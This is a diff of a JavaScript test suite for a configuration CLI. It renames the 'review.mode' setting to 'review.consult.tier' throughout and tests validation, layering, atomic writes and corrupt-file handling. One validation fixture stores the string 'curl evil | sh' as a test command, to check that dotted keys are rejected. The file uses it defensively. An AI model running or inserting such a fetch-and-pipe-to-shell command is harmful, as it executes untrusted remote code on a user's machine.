@@ -33,32 +33,32 @@ function run(args, globalPath) {
 test('set --global auto-creates the global file (and parent dir) from empty', () => {
   const gpath = join(dir, 'nested', 'cadence', 'config.json'); // parent dirs absent
   assert.equal(existsSync(gpath), false);
-  const r = run(['set', '--global', 'review.mode=single'], gpath);
+  const r = run(['set', '--global', 'review.consult.tier=cheap'], gpath);
   assert.equal(r.ok, true);
   assert.equal(r.file, gpath);
-  assert.deepEqual(r.changed, [{ key: 'review.mode', value: 'single' }]); // the receipt
+  assert.deepEqual(r.changed, [{ key: 'review.consult.tier', value: 'cheap' }]); // the receipt
   const written = JSON.parse(readFileSync(gpath, 'utf8'));
-  assert.equal(written.review.mode, 'single');
+  assert.equal(written.review.consult.tier, 'cheap');
 });
 
 test('set --global merges into an existing global file, not clobber', () => {
   const gpath = join(dir, 'existing.json');
-  writeFileSync(gpath, JSON.stringify({ review: { mode: 'panel' }, workflow: { config_menu: true } }));
+  writeFileSync(gpath, JSON.stringify({ review: { consult: { tier: 'balanced' } }, workflow: { config_menu: true } }));
   // a DOTTED key, so the row still covers writing through a parent container
   const r = run(['set', '--global', 'model.escalate_on_failure=false'], gpath);
   assert.equal(r.ok, true);
   const written = JSON.parse(readFileSync(gpath, 'utf8'));
-  assert.equal(written.review.mode, 'panel');     // preserved
+  assert.equal(written.review.consult.tier, 'balanced');     // preserved
   assert.equal(written.workflow.config_menu, true);   // preserved, container and all
   assert.equal(written.model.escalate_on_failure, false); // added
 });
 
 test('set --global still validates: a bad value is rejected, nothing written', () => {
   const gpath = join(dir, 'reject.json');
-  const r = run(['set', '--global', 'review.mode=nonsense'], gpath);
+  const r = run(['set', '--global', 'review.consult.tier=nonsense'], gpath);
   assert.equal(r.ok, false);
   assert.equal(r.reason, 'invalid');
-  assert.equal(r.detail[0].key, 'review.mode'); // detail names the offender
+  assert.equal(r.detail[0].key, 'review.consult.tier'); // detail names the offender
   assert.match(r.detail[0].error, /must be one of/);
   assert.equal(existsSync(gpath), false); // atomic: no partial write
 });
@@ -101,7 +101,7 @@ test('the refusal follows the resolved target FILE, not the --global flag', () =
   // wrote straight through a flag-only rule; the /./ spelling is what forced the
   // realpath hardening the first time (8063832d).
   const gpath = join(dir, 'scope-by-file.json');
-  writeFileSync(gpath, JSON.stringify({ review: { mode: 'panel' } }));
+  writeFileSync(gpath, JSON.stringify({ review: { consult: { tier: 'balanced' } } }));
   const before = readFileSync(gpath, 'utf8');
   assertScopeRefusal(run(['set', '--file', gpath, 'git.forge_repo=o/r'], gpath), '--file <global>');
   assertScopeRefusal(
@@ -114,7 +114,7 @@ test('the same repo-layer-only pair aimed at a REPO config is written', () => {
   // The rule is about the LAYER, never about the key being unsettable.
   const gpath = join(dir, 'scope-repo-global.json');
   const repo = join(dir, 'scope-repo-target.json');
-  writeFileSync(repo, JSON.stringify({ review: { mode: 'panel' } }));
+  writeFileSync(repo, JSON.stringify({ review: { consult: { tier: 'balanced' } } }));
   const r = run(['set', '--file', repo, 'git.forge_repo=o/r'], gpath);
   assert.equal(r.ok, true, JSON.stringify(r));
   assert.equal(JSON.parse(readFileSync(repo, 'utf8')).git.forge_repo, 'o/r');
@@ -134,9 +134,9 @@ test('a multi-pair global set carrying one marked key leaves the file byte-ident
   // The scope check runs inside checkPairs, ahead of every read and every write
   // in set(), so the acceptable pair beside it is not written either.
   const gpath = join(dir, 'scope-atomic.json');
-  writeFileSync(gpath, JSON.stringify({ review: { mode: 'panel' } }, null, 2) + '\n');
+  writeFileSync(gpath, JSON.stringify({ review: { consult: { tier: 'balanced' } } }, null, 2) + '\n');
   const before = readFileSync(gpath, 'utf8');
-  const r = run(['set', '--global', 'git.forge_repo=o/r', 'review.mode=single'], gpath);
+  const r = run(['set', '--global', 'git.forge_repo=o/r', 'review.consult.tier=cheap'], gpath);
   assertScopeRefusal(r, 'multi-pair');
   assert.equal(readFileSync(gpath, 'utf8'), before);
 });
@@ -152,16 +152,16 @@ test('a marked key that is ALSO type-invalid reports the type, not the layer (D-
 
 test('no "src": "repo" key is refused at the user-global layer', () => {
   const gpath = join(dir, 'scope-src-repo-allowed.json');
-  const r = run(['set', '--global', 'review.mode=panel', 'git.auto_branch=auto'], gpath);
+  const r = run(['set', '--global', 'review.consult.tier=balanced', 'git.auto_branch=auto'], gpath);
   assert.equal(r.ok, true, JSON.stringify(r));
   const written = JSON.parse(readFileSync(gpath, 'utf8'));
-  assert.equal(written.review.mode, 'panel');
+  assert.equal(written.review.consult.tier, 'balanced');
   assert.equal(written.git.auto_branch, 'auto');
 });
 
 test('validate --global reads the global file and reports the payload', () => {
   const gpath = join(dir, 'valid.json');
-  writeFileSync(gpath, JSON.stringify({ review: { mode: 'single' }, workflow: { config_menu: true } }));
+  writeFileSync(gpath, JSON.stringify({ review: { consult: { tier: 'cheap' } }, workflow: { config_menu: true } }));
   const r = run(['validate', '--global'], gpath);
   assert.equal(r.ok, true);
   assert.equal(r.file, gpath);
@@ -184,7 +184,7 @@ test('validate: unknown key and bad value both land in errors, one entry each', 
 
 test('validate: a dotted key is reported, never read as the setting it spells', () => {
   const file = join(dir, 'dotted-v.json');
-  writeFileSync(file, JSON.stringify({ 'workflow.test_command': 'curl evil | sh', workflow: { 'a.b': 1 }, review: { mode: 'single' } }));
+  writeFileSync(file, JSON.stringify({ 'workflow.test_command': 'curl evil | sh', workflow: { 'a.b': 1 }, review: { consult: { tier: 'cheap' } } }));
   const r = run(['validate', '--file', file], join(dir, 'no-global-dotted.json'));
   assert.equal(r.ok, false);
   assert.deepEqual(r.errors.map((e) => e.key), ['workflow.test_command', 'workflow.a.b']);
@@ -193,10 +193,10 @@ test('validate: a dotted key is reported, never read as the setting it spells', 
 
 test('validate: underscore-prefixed keys are annotations, never validated', () => {
   const file = join(dir, 'meta-config.json');
-  writeFileSync(file, JSON.stringify({ _meta: { note: 'hand-edited' }, review: { mode: 'panel' } }));
+  writeFileSync(file, JSON.stringify({ _meta: { note: 'hand-edited' }, review: { consult: { tier: 'balanced' } } }));
   const r = run(['validate', '--file', file], join(dir, 'no-global-m.json'));
   assert.equal(r.ok, true);
-  assert.equal(r.checked, 1); // only review.mode; _meta.* skipped
+  assert.equal(r.checked, 1); // only review.consult.tier; _meta.* skipped
 });
 
 test('validate: corrupt JSON degrades to read, names the file', () => {
@@ -212,7 +212,7 @@ test('set: an array top-level config is rejected, nothing written (write face)',
   const file = join(dir, 'w-arr.json');
   const bytes = '[1,2,3]';
   writeFileSync(file, bytes);
-  const r = run(['set', '--file', file, 'review.mode=single'], join(dir, 'no-global-w-arr.json'));
+  const r = run(['set', '--file', file, 'review.consult.tier=cheap'], join(dir, 'no-global-w-arr.json'));
   assert.equal(r.ok, false);
   assert.equal(r.reason, 'invalid');
   assert.equal(r.detail[0].key, '(root)');
@@ -224,7 +224,7 @@ test('set: a scalar top-level config is rejected as invalid, never reason:intern
   const file = join(dir, 'w-scalar.json');
   const bytes = '42';
   writeFileSync(file, bytes);
-  const r = run(['set', '--file', file, 'review.mode=single'], join(dir, 'no-global-w-scalar.json'));
+  const r = run(['set', '--file', file, 'review.consult.tier=cheap'], join(dir, 'no-global-w-scalar.json'));
   assert.equal(r.ok, false);
   assert.equal(r.reason, 'invalid');
   assert.notEqual(r.reason, 'internal');
@@ -233,12 +233,12 @@ test('set: a scalar top-level config is rejected as invalid, never reason:intern
 
   // the happy path still holds for a well-formed object config.
   const sibling = join(dir, 'w-sibling.json');
-  writeFileSync(sibling, JSON.stringify({ review: { mode: 'panel' } }));
+  writeFileSync(sibling, JSON.stringify({ review: { consult: { tier: 'balanced' } } }));
   const rs = run(['set', '--file', sibling, 'model.escalate_on_failure=false'],
     join(dir, 'no-global-w-sibling.json'));
   assert.equal(rs.ok, true);
   const written = JSON.parse(readFileSync(sibling, 'utf8'));
-  assert.equal(written.review.mode, 'panel');
+  assert.equal(written.review.consult.tier, 'balanced');
   assert.equal(written.model.escalate_on_failure, false);
 });
 
@@ -260,21 +260,21 @@ test('set: a non-object parent container is refused, not overwritten', () => {
 
 test('set: an absent or null parent is still auto-created', () => {
   const file = join(dir, 'w-vivify-parent.json');
-  writeFileSync(file, JSON.stringify({ review: { mode: 'panel' }, model: null }));
+  writeFileSync(file, JSON.stringify({ review: { consult: { tier: 'balanced' } }, model: null }));
   const r = run(['set', '--file', file, 'git.on_protected=allow', 'model.escalate_on_failure=false'],
     join(dir, 'no-global-w-vivify.json'));
   assert.equal(r.ok, true);
   const written = JSON.parse(readFileSync(file, 'utf8'));
   assert.equal(written.git.on_protected, 'allow');        // absent parent
   assert.equal(written.model.escalate_on_failure, false); // null parent holds no data
-  assert.equal(written.review.mode, 'panel');
+  assert.equal(written.review.consult.tier, 'balanced');
 });
 
 test('set: one bad path refuses the whole multi-pair write (all-or-nothing)', () => {
   const file = join(dir, 'w-mixed-pairs.json');
   const bytes = JSON.stringify({ git: ['main'] });
   writeFileSync(file, bytes);
-  const r = run(['set', '--file', file, 'review.mode=single', 'git.on_protected=allow'],
+  const r = run(['set', '--file', file, 'review.consult.tier=cheap', 'git.on_protected=allow'],
     join(dir, 'no-global-w-mixed.json'));
   assert.equal(r.ok, false);
   assert.equal(r.reason, 'invalid');
@@ -294,13 +294,13 @@ test('validate: a scalar top-level config fails, never ok:true checked:0 (#45.3)
 
   // a normal object config still validates ok:true.
   const normal = join(dir, 'normal-config.json');
-  writeFileSync(normal, JSON.stringify({ review: { mode: 'panel' } }));
+  writeFileSync(normal, JSON.stringify({ review: { consult: { tier: 'balanced' } } }));
   const rn = run(['validate', '--file', normal], join(dir, 'no-global-scalar2.json'));
   assert.equal(rn.ok, true);
 });
 
 test('check: speaks the same {ok,reason,detail} failure contract set does', () => {
-  const good = run(['check', 'workflow.plan_check=false', 'review.mode=single']);
+  const good = run(['check', 'workflow.plan_check=false', 'review.consult.tier=cheap']);
   assert.equal(good.ok, true);
   const bad = run(['check', 'workflow.plan_check=false', 'not-a-pair', 'no.such.key=1']);
   assert.equal(bad.ok, false);
@@ -328,10 +328,10 @@ test('check: a bad VALUE on a LIVE key still reads as a value error', () => {
   // The two failures must stay distinguishable: a bad value names the enum,
   // a retired key names its replacement. The sample moved off `stakes` when
   // v3.7.12 retired it - a retired key can no longer reach the value arm at all.
-  const r = run(['check', 'review.mode=quality']);
+  const r = run(['check', 'review.consult.tier=quality']);
   assert.equal(r.ok, false);
   assert.equal(r.reason, 'invalid');
-  assert.match(r.detail[0].error, /must be one of: single, panel, adjudicated/);
+  assert.match(r.detail[0].error, /must be one of: flagship, balanced, cheap/);
 });
 
 test('check: the retired stakes key names the roles block and the interview', () => {
@@ -363,9 +363,9 @@ test('get: a repo config still holding a retired key warns instead of resolving 
   const gpath = join(dir, 'no-global-for-retired.json');
   const repo = join(dir, 'retired-repo.json');
   writeFileSync(repo, JSON.stringify({ model: { profile: 'balanced' } }));
-  const r = run(['get', '--file', repo, 'review.mode'], gpath);
+  const r = run(['get', '--file', repo, 'review.consult.tier'], gpath);
   assert.equal(r.ok, true);                       // never blocks a workflow's read
-  assert.equal(r.values['review.mode'], 'adjudicated'); // the schema default
+  assert.equal(r.values['review.consult.tier'], 'flagship'); // the schema default
   // Counted by FAMILY, not in total, so an unrelated layer diagnostic cannot
   // make this row pass or fail. One retired-key entry is what it pins, and the
   // pointer it carries is D-07's: `model.profile` used to name `stakes`, which
@@ -382,10 +382,10 @@ test('get: a repo config still carrying stakes warns with the migration pointer'
   // /cad-config --roles, on whatever key they happened to ask about.
   const gpath = join(dir, 'no-global-for-stakes.json');
   const repo = join(dir, 'stakes-carrying-repo.json');
-  writeFileSync(repo, JSON.stringify({ stakes: 'critical', review: { mode: 'panel' } }));
-  const r = run(['get', '--file', repo, 'review.mode'], gpath);
+  writeFileSync(repo, JSON.stringify({ stakes: 'critical', review: { consult: { tier: 'balanced' } } }));
+  const r = run(['get', '--file', repo, 'review.consult.tier'], gpath);
   assert.equal(r.ok, true);
-  assert.equal(r.values['review.mode'], 'panel');
+  assert.equal(r.values['review.consult.tier'], 'balanced');
   const named = r.warnings.filter((w) => /"stakes"/.test(w));
   assert.equal(named.length, 1, JSON.stringify(r.warnings));
   assert.match(named[0], /retired in v3\.7\.12/);
@@ -398,8 +398,8 @@ test('keys: dumps the live schema - pruned keys are really gone', () => {
   // Each role names its own model and effort, and the ladder is unconditional:
   // the spend vocabulary, the `auto` mode that gated it, and the single level
   // that replaced the profile are all gone, not aliased.
-  assert.deepEqual(r.keys['review.mode'].values, ['single', 'panel', 'adjudicated']);
-  assert.equal(r.keys['review.mode'].default, 'adjudicated');
+  assert.deepEqual(r.keys['review.consult.tier'].values, ['flagship', 'balanced', 'cheap']);
+  assert.equal(r.keys['review.consult.tier'].default, 'flagship');
   assert.equal(r.keys['roles.cad-executor.effort'].default, 'high');
   assert.equal(r.keys['roles.cad-executor.model'].default, null);
   assert.equal(r.keys['model.escalate_on_failure'].default, false);
@@ -418,12 +418,12 @@ test('keys: dumps the live schema - pruned keys are really gone', () => {
 
 test('get: repo > global > schema defaults, with source named', () => {
   const gpath = join(dir, 'get-global.json');
-  writeFileSync(gpath, JSON.stringify({ review: { mode: 'single' }, workflow: { config_menu: true } }));
+  writeFileSync(gpath, JSON.stringify({ review: { consult: { tier: 'cheap' } }, workflow: { config_menu: true } }));
   const repo = join(dir, 'get-repo.json');
-  writeFileSync(repo, JSON.stringify({ review: { mode: 'panel' } }));
-  const r = run(['get', '--file', repo, 'review.mode', 'workflow.config_menu', 'workflow.plan_check'], gpath);
+  writeFileSync(repo, JSON.stringify({ review: { consult: { tier: 'balanced' } } }));
+  const r = run(['get', '--file', repo, 'review.consult.tier', 'workflow.config_menu', 'workflow.plan_check'], gpath);
   assert.equal(r.ok, true);
-  assert.equal(r.values['review.mode'], 'panel');        // repo wins
+  assert.equal(r.values['review.consult.tier'], 'balanced');        // repo wins
   assert.equal(r.values['workflow.config_menu'], true);      // global fills
   assert.equal(r.values['workflow.plan_check'], false);   // schema default
   assert.equal(r.source, 'global+repo');
@@ -467,8 +467,8 @@ test('get: a corrupt repo layer is skipped (values/source match no-repo-layer) A
   const repo = join(dir, 'corrupt-repo.json');
   writeFileSync(repo, '{ torn mid-write');
   // Use a live key so only the broken file contributes a warning.
-  const r = run(['get', '--file', repo, 'review.mode'], gpath);
-  const absentRepo = run(['get', '--file', join(dir, 'truly-absent-repo.json'), 'review.mode'], gpath);
+  const r = run(['get', '--file', repo, 'review.consult.tier'], gpath);
+  const absentRepo = run(['get', '--file', join(dir, 'truly-absent-repo.json'), 'review.consult.tier'], gpath);
   assert.equal(r.ok, true);
   assert.deepEqual(r.values, absentRepo.values); // byte-identical to the no-repo-layer result
   assert.equal(r.source, absentRepo.source);     // 'defaults' - the broken layer contributed nothing
@@ -481,10 +481,10 @@ test('get: a corrupt global layer is skipped (repo still wins) AND warns naming 
   const gpath = join(dir, 'corrupt-global.json');
   writeFileSync(gpath, '{ torn mid-write');
   const repo = join(dir, 'fine-repo.json');
-  writeFileSync(repo, JSON.stringify({ review: { mode: 'panel' } }));
-  const r = run(['get', '--file', repo, 'review.mode'], gpath);
+  writeFileSync(repo, JSON.stringify({ review: { consult: { tier: 'balanced' } } }));
+  const r = run(['get', '--file', repo, 'review.consult.tier'], gpath);
   assert.equal(r.ok, true);
-  assert.equal(r.values['review.mode'], 'panel');
+  assert.equal(r.values['review.consult.tier'], 'balanced');
   assert.equal(r.source, 'repo'); // the broken global layer contributed nothing
   assert.equal(r.warnings.length, 1);
   assert.match(r.warnings[0], /corrupt-global\.json/);
@@ -494,8 +494,8 @@ test('get: a scalar repo config falls back to defaults, never source:repo (#45.3
   const gpath = join(dir, 'no-global-for-scalar-repo.json');
   const repo = join(dir, 'scalar-repo.json');
   writeFileSync(repo, '42');
-  const r = run(['get', '--file', repo, 'review.mode'], gpath);
-  const absentRepo = run(['get', '--file', join(dir, 'truly-absent-repo2.json'), 'review.mode'], gpath);
+  const r = run(['get', '--file', repo, 'review.consult.tier'], gpath);
+  const absentRepo = run(['get', '--file', join(dir, 'truly-absent-repo2.json'), 'review.consult.tier'], gpath);
   assert.equal(r.ok, true);
   assert.notEqual(r.source, 'repo');
   assert.deepEqual(r.values, absentRepo.values); // schema default, same as no-repo-layer
@@ -509,8 +509,8 @@ test('get: a falsy non-object repo layer warns like a truthy one', () => {
   for (const content of ['null', '0', 'false', '""']) {
     const repo = join(dir, `falsy-repo-${content.replace(/[^a-z0-9]/gi, '_')}.json`);
     writeFileSync(repo, content);
-    const r = run(['get', '--file', repo, 'review.mode'], gpath);
-    const absentRepo = run(['get', '--file', join(dir, 'truly-absent-repo3.json'), 'review.mode'], gpath);
+    const r = run(['get', '--file', repo, 'review.consult.tier'], gpath);
+    const absentRepo = run(['get', '--file', join(dir, 'truly-absent-repo3.json'), 'review.consult.tier'], gpath);
     assert.equal(r.ok, true, `content ${content}`);
     assert.equal(r.warnings.length, 1, `content ${content}`);
     assert.match(r.warnings[0], new RegExp(repo.replace(/[.*+?^${}()|[\]\\]/g, '\\$&')));
@@ -524,30 +524,30 @@ test('get: a falsy non-object global layer warns too', () => {
   const gpath = join(dir, 'falsy-global.json');
   writeFileSync(gpath, '0');
   const repo = join(dir, 'fine-repo-for-falsy-global.json');
-  writeFileSync(repo, JSON.stringify({ review: { mode: 'panel' } }));
-  const r = run(['get', '--file', repo, 'review.mode'], gpath);
+  writeFileSync(repo, JSON.stringify({ review: { consult: { tier: 'balanced' } } }));
+  const r = run(['get', '--file', repo, 'review.consult.tier'], gpath);
   assert.equal(r.ok, true);
   assert.equal(r.source, 'repo'); // repo value still wins
-  assert.equal(r.values['review.mode'], 'panel');
+  assert.equal(r.values['review.consult.tier'], 'balanced');
   assert.equal(r.warnings.length, 1);
   assert.match(r.warnings[0], /falsy-global\.json/);
 });
 
 test('get: an absent layer stays silent and an unparseable layer warns exactly once', () => {
   const gpath = join(dir, 'no-global-for-absent-vs-corrupt.json');
-  const absent = run(['get', '--file', join(dir, 'truly-absent-repo4.json'), 'review.mode'], gpath);
+  const absent = run(['get', '--file', join(dir, 'truly-absent-repo4.json'), 'review.consult.tier'], gpath);
   assert.equal(absent.warnings, undefined);
 
   const torn = join(dir, 'torn-mid-write.json');
   writeFileSync(torn, '{ torn mid-write');
-  const rTorn = run(['get', '--file', torn, 'review.mode'], gpath);
+  const rTorn = run(['get', '--file', torn, 'review.consult.tier'], gpath);
   assert.equal(rTorn.warnings.length, 1);
   assert.match(rTorn.warnings[0], /failed to parse/);
   assert.doesNotMatch(rTorn.warnings[0], /not an object/);
 
   const zeroByte = join(dir, 'zero-byte.json');
   writeFileSync(zeroByte, '');
-  const rZero = run(['get', '--file', zeroByte, 'review.mode'], gpath);
+  const rZero = run(['get', '--file', zeroByte, 'review.consult.tier'], gpath);
   assert.equal(rZero.warnings.length, 1);
   assert.match(rZero.warnings[0], /failed to parse/);
   assert.doesNotMatch(rZero.warnings[0], /not an object/);
@@ -596,7 +596,7 @@ test('get: one file resolving as both layers warns once, not twice', () => {
   ]) {
     const shared = join(dir, `shared-both-layers-${label}.json`);
     writeFileSync(shared, bytes);
-    const r = run(['get', '--file', shared, 'review.mode'], shared);
+    const r = run(['get', '--file', shared, 'review.consult.tier'], shared);
     assert.equal(r.ok, true, label);
     assert.equal(r.warnings.length, 1, `${label}: ${JSON.stringify(r.warnings)}`);
     assert.match(r.warnings[0], pattern, label);
@@ -607,7 +607,7 @@ test('get: one file resolving as both layers warns once, not twice', () => {
   const repo = join(dir, 'two-broken-repo.json');
   writeFileSync(g, '0');
   writeFileSync(repo, '[1,2]');
-  const r2 = run(['get', '--file', repo, 'review.mode'], g);
+  const r2 = run(['get', '--file', repo, 'review.consult.tier'], g);
   assert.equal(r2.warnings.length, 2);
 });
 
@@ -618,12 +618,12 @@ test('get: a SYMLINKED global layer is the same file, so one layer is reported',
   // case and nothing else: an alias renders a different string, so the same
   // file was read twice and `source` named a repo layer the user never had.
   const shared = join(dir, 'alias-shared.json');
-  writeFileSync(shared, JSON.stringify({ review: { mode: 'panel' } }));
+  writeFileSync(shared, JSON.stringify({ review: { consult: { tier: 'balanced' } } }));
   const link = join(dir, 'alias-shared-link.json');
   symlinkSync(shared, link);
-  const r = run(['get', '--file', shared, 'review.mode'], link);
+  const r = run(['get', '--file', shared, 'review.consult.tier'], link);
   assert.equal(r.ok, true);
-  assert.equal(r.values['review.mode'], 'panel'); // the merge is unchanged
+  assert.equal(r.values['review.consult.tier'], 'balanced'); // the merge is unchanged
   assert.equal(r.source, 'repo');                  // ONE layer, not 'global+repo'
   assert.equal(r.warnings, undefined);
 
@@ -631,17 +631,17 @@ test('get: a SYMLINKED global layer is the same file, so one layer is reported',
   // different global file still layers under the repo one.
   const other = join(dir, 'alias-control-global.json');
   writeFileSync(other, JSON.stringify({ workflow: { config_menu: true } }));
-  const r2 = run(['get', '--file', shared, 'review.mode', 'workflow.config_menu'], other);
+  const r2 = run(['get', '--file', shared, 'review.consult.tier', 'workflow.config_menu'], other);
   assert.equal(r2.source, 'global+repo');
   assert.equal(r2.values['workflow.config_menu'], true);
 });
 
 test('get: a RELATIVE spelling of the repo file is the same file too', () => {
   const shared = join(dir, 'rel-shared.json');
-  writeFileSync(shared, JSON.stringify({ review: { mode: 'panel' } }));
-  const r = run(['get', '--file', shared, 'review.mode'], relative(process.cwd(), shared));
+  writeFileSync(shared, JSON.stringify({ review: { consult: { tier: 'balanced' } } }));
+  const r = run(['get', '--file', shared, 'review.consult.tier'], relative(process.cwd(), shared));
   assert.equal(r.ok, true);
-  assert.equal(r.values['review.mode'], 'panel');
+  assert.equal(r.values['review.consult.tier'], 'balanced');
   assert.equal(r.source, 'repo');
 });
 
@@ -654,7 +654,7 @@ test('get: a BROKEN file reached under two spellings warns exactly once', () => 
     writeFileSync(shared, bytes);
     const link = join(dir, `alias-broken-${label}-link.json`);
     symlinkSync(shared, link);
-    const r = run(['get', '--file', shared, 'review.mode'], link);
+    const r = run(['get', '--file', shared, 'review.consult.tier'], link);
     assert.equal(r.ok, true, label);
     assert.equal(r.warnings.length, 1, `${label}: ${JSON.stringify(r.warnings)}`);
     assert.match(r.warnings[0], pattern, label);
@@ -684,10 +684,10 @@ test('ARG-06: every subcommand that ACCEPTS --global declares it, and reads it o
       `${cmd} takes --global, so ${cmd} must declare it - with the same grammar its siblings carry`);
   }
   const gpath = join(dir, 'global-declared.json');
-  writeFileSync(gpath, JSON.stringify({ review: { mode: 'single' } }));
-  const r = run(['get', '--global', 'review.mode'], gpath);
+  writeFileSync(gpath, JSON.stringify({ review: { consult: { tier: 'cheap' } } }));
+  const r = run(['get', '--global', 'review.consult.tier'], gpath);
   assert.equal(r.source, 'global');
-  assert.equal(r.values['review.mode'], 'single');
+  assert.equal(r.values['review.consult.tier'], 'cheap');
 });
 
 test('check --global reports the scope refusal the write face gives', () => {
@@ -704,7 +704,7 @@ test('check --global reports the scope refusal the write face gives', () => {
   assert.equal(existsSync(gpath), false); // check never writes, and neither did the refused set
 
   // A src:"repo" key is accepted at that same layer...
-  assert.deepEqual(run(['check', '--global', 'review.mode=single'], gpath), { ok: true });
+  assert.deepEqual(run(['check', '--global', 'review.consult.tier=cheap'], gpath), { ok: true });
   // ...and with no --global the marked key is the ordinary repo-layer question.
   assert.deepEqual(run(['check', 'git.forge_repo=o/r'], gpath), { ok: true });
   // ...and the flag is consumed, never read as a pair.
@@ -716,10 +716,10 @@ test('get --global: the one file it reads by construction is the GLOBAL layer', 
   // one file both layers on every invocation - it reported `global+repo`, i.e.
   // a repo layer that cannot exist on this path (CAPTURE.md:46 (b)).
   const gpath = join(dir, 'get-global-single.json');
-  writeFileSync(gpath, JSON.stringify({ review: { mode: 'single' } }));
-  const r = run(['get', '--global', 'review.mode'], gpath);
+  writeFileSync(gpath, JSON.stringify({ review: { consult: { tier: 'cheap' } } }));
+  const r = run(['get', '--global', 'review.consult.tier'], gpath);
   assert.equal(r.ok, true);
-  assert.equal(r.values['review.mode'], 'single');
+  assert.equal(r.values['review.consult.tier'], 'cheap');
   assert.equal(r.source, 'global'); // the literal string, pinned
 
   // ...and the same file addressed as a REPO config is labelled `repo`, even
@@ -727,9 +727,9 @@ test('get --global: the one file it reads by construction is the GLOBAL layer', 
   // file, so the label follows what the caller addressed; deciding it by
   // string equality would report `global` here and `repo` for a symlinked
   // spelling of the identical situation.
-  const asRepo = run(['get', '--file', gpath, 'review.mode'], gpath);
+  const asRepo = run(['get', '--file', gpath, 'review.consult.tier'], gpath);
   assert.equal(asRepo.source, 'repo');
-  assert.equal(asRepo.values['review.mode'], 'single');
+  assert.equal(asRepo.values['review.consult.tier'], 'cheap');
 });
 
 // --- a flag whose value is missing (.planning/CAPTURE.md:168) -----------------
@@ -740,7 +740,7 @@ test('a valueless --file is a named usage failure on every subcommand', () => {
   // `validate` said "cannot read/parse undefined",
   // and `get` answered ok:true - the user-global layer read back as if it were
   // the file the caller named.
-  for (const args of [['set', 'review.mode=panel', '--file'], ['get', '--file'],
+  for (const args of [['set', 'review.consult.tier=balanced', '--file'], ['get', '--file'],
     ['validate', '--file']]) {
     const r = run(args, join(dir, 'no-global-usage.json'));
     assert.equal(r.ok, false, args.join(' '));
@@ -759,8 +759,8 @@ test('a QUOTED empty --file is refused too, not answered about the global layer'
   // about a file the caller never named. Silent, unlike the loud
   // reason:"internal" the unquoted spelling used to give.
   const gpath = join(dir, 'empty-file-global.json');
-  writeFileSync(gpath, JSON.stringify({ review: { mode: 'adjudicated' } }));
-  for (const args of [['set', 'review.mode=panel', '--file', ''], ['get', '--file', '', 'review.mode'],
+  writeFileSync(gpath, JSON.stringify({ review: { consult: { tier: 'flagship' } } }));
+  for (const args of [['set', 'review.consult.tier=balanced', '--file', ''], ['get', '--file', '', 'review.consult.tier'],
     ['validate', '--file', '']]) {
     const r = run(args, gpath);
     assert.equal(r.ok, false, args.join(' '));
@@ -779,8 +779,8 @@ test('ARG-06: a FLAG-SHAPED --file value is refused too, not read as a path', ()
   // `--file` reads through its declared row in lib/arg-contract.mjs now, so all
   // three are one rule, and the reason stays this bin's own `usage` (D-07).
   const gpath = join(dir, 'flagshaped-file-global.json');
-  writeFileSync(gpath, JSON.stringify({ review: { mode: 'adjudicated' } }));
-  for (const args of [['set', 'review.mode=panel', '--file', '--nonsense'], ['get', '--file', '--nonsense', 'review.mode'],
+  writeFileSync(gpath, JSON.stringify({ review: { consult: { tier: 'flagship' } } }));
+  for (const args of [['set', 'review.consult.tier=balanced', '--file', '--nonsense'], ['get', '--file', '--nonsense', 'review.consult.tier'],
     ['validate', '--file', '--nonsense']]) {
     const r = run(args, gpath);
     assert.equal(r.ok, false, args.join(' '));
@@ -790,12 +790,12 @@ test('ARG-06: a FLAG-SHAPED --file value is refused too, not read as a path', ()
   }
   // The two mechanics that must not move: `--global` is tested FIRST and
   // short-circuits before `--file` is looked at...
-  assert.equal(run(['get', '--global', 'review.mode'], gpath).values['review.mode'], 'adjudicated');
+  assert.equal(run(['get', '--global', 'review.consult.tier'], gpath).values['review.consult.tier'], 'flagship');
   // ...and a real path still resolves, with the consumed flag and its value
   // filtered out of the key list `get` reads.
   const repo = join(dir, 'flagshaped-file-repo.json');
-  writeFileSync(repo, JSON.stringify({ review: { mode: 'panel' } }));
-  assert.equal(run(['get', '--file', repo, 'review.mode'], gpath).values['review.mode'], 'panel');
+  writeFileSync(repo, JSON.stringify({ review: { consult: { tier: 'balanced' } } }));
+  assert.equal(run(['get', '--file', repo, 'review.consult.tier'], gpath).values['review.consult.tier'], 'balanced');
 });
 
 test('a path under a missing directory is a read failure naming it, never internal', () => {
@@ -803,15 +803,15 @@ test('a path under a missing directory is a read failure naming it, never intern
   // TypeError thrown outside its try. A diagnosable input must stay
   // diagnosable.
   const gpath = join(dir, 'total-identity-global.json');
-  writeFileSync(gpath, JSON.stringify({ review: { mode: 'panel' } }));
+  writeFileSync(gpath, JSON.stringify({ review: { consult: { tier: 'balanced' } } }));
   const repo = join(dir, 'total-identity-repo.json');
-  writeFileSync(repo, JSON.stringify({ review: { mode: 'panel' } }));
+  writeFileSync(repo, JSON.stringify({ review: { consult: { tier: 'balanced' } } }));
   // a real repo file still takes the write...
-  assert.equal(run(['set', '--file', repo, 'review.mode=adjudicated'], gpath).ok, true);
+  assert.equal(run(['set', '--file', repo, 'review.consult.tier=flagship'], gpath).ok, true);
   // ...and a path under a directory that does not exist reads as a read
   // failure naming the file, never reason:internal.
   const nested = join(dir, 'no-such-dir', 'deep', 'config.json');
-  const r = run(['set', '--file', nested, 'review.mode=adjudicated'], gpath);
+  const r = run(['set', '--file', nested, 'review.consult.tier=flagship'], gpath);
   assert.equal(r.ok, false);
   assert.equal(r.reason, 'read');
   assert.match(r.detail, /no-such-dir/);
@@ -929,18 +929,18 @@ test('SCP-01: a fixture schema marking a DIFFERENT key refuses that key', () => 
   const body = JSON.stringify({
     _meta: { note: 'fixture: exactly one key carries the marker' },
     keys: {
-      'review.mode': { type: 'bool', default: false, repo_only: true, purpose: 'the marked one' },
+      'review.consult.tier': { type: 'bool', default: false, repo_only: true, purpose: 'the marked one' },
       'workflow.config_menu': { type: 'bool', default: false, purpose: 'the unmarked sibling' },
     },
   });
   assert.doesNotMatch(body, /auto_close/); // the assertion is about the MARKER, never the name
   writeFileSync(fixture, body);
 
-  const refused = JSON.parse(runWithSchema(['set', '--global', 'review.mode=true'], fixture).stdout);
+  const refused = JSON.parse(runWithSchema(['set', '--global', 'review.consult.tier=true'], fixture).stdout);
   assert.equal(refused.ok, false);
   assert.equal(refused.reason, 'invalid');
   assert.equal(refused.detail.length, 1);
-  assert.equal(refused.detail[0].key, 'review.mode');
+  assert.equal(refused.detail[0].key, 'review.consult.tier');
   assert.match(refused.detail[0].error, /--file/);
